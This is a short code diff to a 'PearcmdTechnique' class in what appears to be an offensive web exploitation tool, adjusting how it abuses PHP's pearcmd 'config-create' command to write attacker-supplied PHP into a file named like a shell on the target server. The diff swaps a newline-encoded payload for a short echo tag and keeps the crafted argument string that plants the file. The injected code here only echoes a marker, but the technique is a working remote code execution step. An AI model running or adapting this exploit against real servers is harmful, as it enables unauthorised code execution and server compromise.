@@ -263,12 +263,9 @@ class PearcmdTechnique(BaseTechnique):
         """
         marker = random_string()
         shell_name = f'bttea_{random_string()}.php'
-        # Use <?php with %0A (URL-encoded newline) as the required
-        # whitespace separator — PHP URL-decodes argv elements, so
-        # %0A becomes \n which is valid whitespace after <?php.
-        # Cannot use literal space (breaks HTTP request line) or +
-        # (splits PHP argv).
-        php_code_url = f'<?php%0Aecho"{marker}";?>'
+        # Use <?= short echo tag — no whitespace needed after the
+        # opening tag, so no %0A (which PHP argv does NOT url-decode).
+        php_code_url = f'<?="{marker}"?>'
 
         self.logger.info(
             "attempting pearcmd config-create exploitation "
@@ -276,7 +273,6 @@ class PearcmdTechnique(BaseTechnique):
 
         for write_dir in self._get_config_create_dirs():
             shell_path = f'{write_dir}/{shell_name}'
-            # argv: config-create  /<?php\necho"marker";?>  /tmp/shell.php
             argv_part = f'+config-create+/{php_code_url}+{shell_path}'
 
             self.logger.debug(
